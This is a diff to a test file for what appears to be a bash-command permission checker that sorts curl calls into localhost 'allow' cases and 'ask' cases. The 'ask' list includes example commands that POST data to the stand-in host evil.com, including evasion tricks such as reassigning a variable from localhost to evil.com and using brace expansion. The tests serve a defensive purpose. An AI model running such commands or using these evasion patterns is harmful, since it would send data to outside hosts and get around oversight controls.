@@ -403,6 +403,12 @@ const LOCALHOST = [
   bash('curl -d x "http://localhost/$(echo x)"'),
   bash('curl -d x "http://localhost:3030/api/v1/$ep"'),
   bash('http "localhost:3000/$path"'),
+  // A static loopback assignment resolves later URL operands, including inside
+  // a command substitution, but only before control flow is involved.
+  bash("B=http://localhost:3030/api/v1; curl -s -X POST $B/auth/login -d '{}'"),
+  bash('B=http://localhost:3030/api/v1; curl -s "$B/section"'),
+  bash("B=http://localhost:3030/api/v1; T=$(curl -s -X POST $B/auth/login -d '{}' | jq -r .token); curl -s -H \"Authorization: Bearer $T\" \"$B/section\""),
+  bash('export B=http://localhost:3030/api/v1; curl -s "$B/section"'),
 ];
 for (const c of LOCALHOST) test(`localhost: no decision at default switches: ${label(c)}`, () => assert.equal(run(c).decision, "allow", run(c).reason));
 
@@ -427,6 +433,11 @@ const LOCAL_ASK = [
   bash('curl -d x "http://localhost:$PORT/path"'),
   bash('curl -d x "http://localhost$X/path"'),
   bash('curl -d x "http://evil.com/$X"'),
+  bash("B=http://evil.com; curl -d x $B/x"),
+  bash("B=http://localhost; B=http://evil.com; curl -d x $B/x"),
+  bash("B=http://localhost; if true; then curl -d x $B/x; fi"),
+  bash('B=http://localhost; curl -d x "$B:$PORT/x"'),
+  bash("T=$(curl -d x $B/x); B=http://localhost"),
   bash("curl -d x http://localhost{,.evil.com}/"),
   bash("http_proxy=http://p curl -d x http://localhost/"),
   bash("ALL_PROXY=http://p curl -d x http://localhost/"),
